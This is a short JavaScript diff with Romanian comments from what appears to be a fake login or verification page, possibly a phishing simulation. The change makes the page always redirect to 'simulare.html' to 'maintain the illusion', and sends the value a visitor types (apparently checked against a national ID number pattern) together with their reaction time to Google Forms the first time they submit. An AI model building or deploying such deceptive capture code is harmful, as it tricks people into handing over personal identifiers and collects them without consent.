@@ -80,22 +80,23 @@ $(document).ready(function () {
             }, 800); 
         }
 
-        // =========================
+       // =========================
         // SUCCES (DOAR PENTRU USERI VALIDAȚI)
         // =========================
         function success(tipContUrl) {
+            // 1. Redirecționarea trebuie să se execute MEREU pentru a menține iluzia
+            redirectWithDelay("simulare.html?tip_cont=" + tipContUrl);
+
+            // 2. Blocăm DOAR trimiterea repetată de date către Google Forms (ca să nu ai spam în Excel)
             if (localStorage.getItem("success_" + token)) return;
             localStorage.setItem("success_" + token, "1");
 
-            // Acum trimitem "user_introdus" strict pentru utilizatorii care au trecut de validare
+            // 3. Trimitem datele strict prima dată
             send("user_introdus", inputVal, "");
             
-            // Trimitem "logare_succes" curat, simplu, exact cum ai cerut, cu o ușoară întârziere pentru a nu bloca trimiterea anterioară
             setTimeout(function() {
                 send("logare_succes", inputVal, reactionTime);
             }, 250); 
-
-            redirectWithDelay("simulare.html?tip_cont=" + tipContUrl);
         }
 
         if (cnpPattern.test(inputVal)) {
